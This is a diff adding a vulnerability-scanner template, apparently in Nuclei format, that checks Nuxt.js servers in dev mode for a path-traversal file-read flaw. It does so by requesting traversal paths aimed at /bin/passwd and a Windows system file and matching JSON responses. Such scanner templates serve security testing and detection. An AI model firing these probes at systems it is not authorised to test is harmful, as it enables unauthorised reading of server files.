@@ -1,0 +1,37 @@
+id: nuxt-js-semi-lfi
+name: Semi Arbitrary File Read in Dev Mode - Nuxt.js
+author: DhiyaneshDK
+severity: medium
+description: Arbitrary File Read in Dev Mode in Nuxt.js
+tags:
+- huntr
+- lfi
+- nuxtjs
+- vuln
+- nuclei
+references:
+- https://huntr.dev/bounties/7840cd32-af15-40cb-a148-7ef3dff4a0c2/
+- https://bryces.io/blog/nuxt3
+- https://twitter.com/fofabot/status/1669339995780558849
+info:
+  cwe-id: CWE-22
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /__nuxt_vite_node__/module//bin/passwd
+  - /__nuxt_vite_node__/module/C:/Windows/System32/calc.exe
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - '"plugin":'
+    - '"pluginCode":'
+    - '"id":'
+  - type: word
+    part: header
+    words:
+    - application/json
+    case-insensitive: true
